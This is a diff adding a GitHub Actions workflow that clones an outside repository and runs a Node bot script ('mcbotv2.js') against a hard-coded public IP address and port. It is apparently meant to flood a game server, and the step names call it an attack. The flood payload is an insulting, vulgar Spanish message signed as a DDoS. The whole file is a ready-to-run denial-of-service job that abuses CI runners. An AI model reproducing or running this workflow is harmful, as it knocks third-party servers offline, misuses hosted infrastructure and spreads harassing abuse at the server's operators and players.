@@ -1,0 +1,24 @@
+name: Ata1a
+on:
+  workflow_dispatch:
+
+jobs:
+  anak:
+    runs-on: ubuntu-latest
+    timeout-minutes: 1
+    
+    steps:
+      - name: Clonar repositorio
+        run: |
+          git clone https://github.com/zjonch14/ssh2.git
+          
+      - name: Entrar y ejecutar ataque
+        run: |
+          cd ssh2
+          timeout 20 node mcbotv2.js 131.196.198.112 25575 Aa 44444 20 "/register Gays1*923|Gerardo Me la mama y Superman me la pela Estupidos de mierda kakkaka Ddos By not xion" 11
+          
+      - name: Limpiar
+        if: always()
+        run: |
+          echo "✅ Ataque completado después de 20 segundos"
+          sleep 2
